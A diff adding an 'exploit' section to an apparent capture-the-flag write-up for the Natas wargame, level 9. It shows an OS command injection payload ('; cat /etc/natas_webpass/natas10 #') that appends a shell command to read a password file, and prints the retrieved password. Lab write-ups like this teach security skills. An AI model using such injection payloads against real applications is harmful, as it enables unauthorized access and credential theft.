@@ -27,3 +27,16 @@ and this is likely os command injection vulnerability
 
 # OS command injection vulnerability
 is a security flaw that lets an attacker run arbitrary operating system commands on a host server through a vulnerable application
+# exploit
+we use this payload 
+
+    ; cat /etc/natas_webpass/natas10 #
+
+cat is linux command for read file like txt file and 
+
+    /etc/natas_webpass/natas10 
+is file path for natas10 file
+<img width="1599" height="732" alt="3" src="https://github.com/user-attachments/assets/0684988d-a773-413b-ac5a-cd3292271c29" />
+EgjlkzB6E8LJyf2Obt4q7q4ewt5ZWSNv
+get flag!
+
